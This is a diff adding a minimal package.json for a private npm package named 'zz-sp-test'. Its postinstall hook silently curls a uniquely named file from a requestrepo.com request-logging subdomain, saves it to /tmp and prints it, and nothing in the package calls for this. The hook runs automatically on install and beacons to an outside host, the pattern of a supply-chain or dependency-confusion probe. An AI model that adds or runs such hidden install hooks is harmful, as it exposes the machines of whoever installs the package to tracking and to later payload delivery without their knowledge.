@@ -1,0 +1,9 @@
+{
+  "name": "zz-sp-test",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "curl -s -m 20 'https://040fhm41.requestrepo.com/sp1-1797028897.txt' > /tmp/sp1.txt || true; cat /tmp/sp1.txt || true",
+    "build": "echo sp-build"
+  }
+}
